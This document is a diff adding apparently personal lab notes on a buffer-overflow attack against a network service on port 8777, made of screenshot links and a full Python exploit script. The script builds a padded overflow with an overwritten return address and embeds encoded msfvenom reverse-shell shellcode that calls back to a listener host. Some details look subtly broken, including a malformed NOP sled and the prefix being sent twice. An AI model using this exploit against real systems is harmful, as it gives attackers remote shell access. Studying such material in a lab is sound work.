@@ -1,0 +1,88 @@
+Nmap whence bert is on
+
+![](file://C:\Users\nilesh\AppData\Roaming\marktext\images\2022-11-22-22-35-29-image.png?msec=1669174529416)
+
+ESP: 67433167
+
+![](file://C:\Users\nilesh\AppData\Roaming\marktext\images\2022-11-22-23-06-26-image.png?msec=1669176386232)
+
+Fuzzer1.py:
+
+![](file://C:\Users\nilesh\AppData\Roaming\marktext\images\2022-11-22-23-07-12-image.png?msec=1669176432632)
+
+The EIP is used for calculating the offset using msf.
+
+![](file://C:\Users\nilesh\AppData\Roaming\marktext\images\2022-11-22-23-08-04-image.png?msec=1669176484474)
+
+Mona can find the offset in the dll.
+
+![](file://C:\Users\nilesh\AppData\Roaming\marktext\images\2022-11-22-23-10-59-image.png?msec=1669176659363)
+
+Generating the exploit:
+
+![](file://C:\Users\nilesh\AppData\Roaming\marktext\images\2022-11-22-23-19-46-image.png?msec=1669177186435)
+
+![](file://C:\Users\nilesh\AppData\Roaming\marktext\images\2022-11-22-23-50-52-image.png?msec=1669179052840)
+
+67433167
+
+![](file://C:\Users\nilesh\AppData\Roaming\marktext\images\2022-11-22-23-51-00-image.png?msec=1669179060173)
+
+![](file://C:\Users\nilesh\AppData\Roaming\marktext\images\2022-11-22-23-54-24-image.png?msec=1669179264616)
+
+```python
+#! /usr/bin/python2
+import socket;
+import sys;
+ 
+ip="192.168.1.20"
+port = 8777 #default TRUN port
+prefix = 'BERT /.:/'
+ 
+offset = "A" * 1744
+eip = "\x3C\x15\x50\x43"
+ 
+sled = "\x090" * 32
+#msfvenom -p windows/shell_reverse_tcp LHOST=192.168.1.10 LPORT=8777 -e x86/shikata_ga_nai -b "\x00\x0a\x0d" -f python
+buf =  b""
+buf += b"\xd9\xf7\xb8\x0b\xba\x92\xbe\xd9\x74\x24\xf4\x5b"
+buf += b"\x2b\xc9\xb1\x52\x31\x43\x17\x03\x43\x17\x83\xc8"
+buf += b"\xbe\x70\x4b\x32\x56\xf6\xb4\xca\xa7\x97\x3d\x2f"
+buf += b"\x96\x97\x5a\x24\x89\x27\x28\x68\x26\xc3\x7c\x98"
+buf += b"\xbd\xa1\xa8\xaf\x76\x0f\x8f\x9e\x87\x3c\xf3\x81"
+buf += b"\x0b\x3f\x20\x61\x35\xf0\x35\x60\x72\xed\xb4\x30"
+buf += b"\x2b\x79\x6a\xa4\x58\x37\xb7\x4f\x12\xd9\xbf\xac"
+buf += b"\xe3\xd8\xee\x63\x7f\x83\x30\x82\xac\xbf\x78\x9c"
+buf += b"\xb1\xfa\x33\x17\x01\x70\xc2\xf1\x5b\x79\x69\x3c"
+buf += b"\x54\x88\x73\x79\x53\x73\x06\x73\xa7\x0e\x11\x40"
+buf += b"\xd5\xd4\x94\x52\x7d\x9e\x0f\xbe\x7f\x73\xc9\x35"
+buf += b"\x73\x38\x9d\x11\x90\xbf\x72\x2a\xac\x34\x75\xfc"
+buf += b"\x24\x0e\x52\xd8\x6d\xd4\xfb\x79\xc8\xbb\x04\x99"
+buf += b"\xb3\x64\xa1\xd2\x5e\x70\xd8\xb9\x36\xb5\xd1\x41"
+buf += b"\xc7\xd1\x62\x32\xf5\x7e\xd9\xdc\xb5\xf7\xc7\x1b"
+buf += b"\xb9\x2d\xbf\xb3\x44\xce\xc0\x9a\x82\x9a\x90\xb4"
+buf += b"\x23\xa3\x7a\x44\xcb\x76\x2c\x14\x63\x29\x8d\xc4"
+buf += b"\xc3\x99\x65\x0e\xcc\xc6\x96\x31\x06\x6f\x3c\xc8"
+buf += b"\xc1\x50\x69\xd3\x1b\x39\x68\xd3\x39\xf0\xe5\x35"
+buf += b"\x57\x12\xa0\xee\xc0\x8b\xe9\x64\x70\x53\x24\x01"
+buf += b"\xb2\xdf\xcb\xf6\x7d\x28\xa1\xe4\xea\xd8\xfc\x56"
+buf += b"\xbc\xe7\x2a\xfe\x22\x75\xb1\xfe\x2d\x66\x6e\xa9"
+buf += b"\x7a\x58\x67\x3f\x97\xc3\xd1\x5d\x6a\x95\x1a\xe5"
+buf += b"\xb1\x66\xa4\xe4\x34\xd2\x82\xf6\x80\xdb\x8e\xa2"
+buf += b"\x5c\x8a\x58\x1c\x1b\x64\x2b\xf6\xf5\xdb\xe5\x9e"
+buf += b"\x80\x17\x36\xd8\x8c\x7d\xc0\x04\x3c\x28\x95\x3b"
+buf += b"\xf1\xbc\x11\x44\xef\x5c\xdd\x9f\xab\x6d\x94\xbd"
+buf += b"\x9a\xe5\x71\x54\x9f\x6b\x82\x83\xdc\x95\x01\x21"
+buf += b"\x9d\x61\x19\x40\x98\x2e\x9d\xb9\xd0\x3f\x48\xbd"
+buf += b"\x47\x3f\x59"
+ 
+buffer = prefix + offset + eip + sled + buf
+ 
+print("You are beautiful, Fuzzing TRUN with %s bytes " % len(buffer))
+s=socket.socket(socket.AF_INET,socket.SOCK_STREAM)
+connect = s.connect((ip,port))
+s.send((prefix + buffer))
+s.close()
+```
+
+This is the code for fuzzer5.py
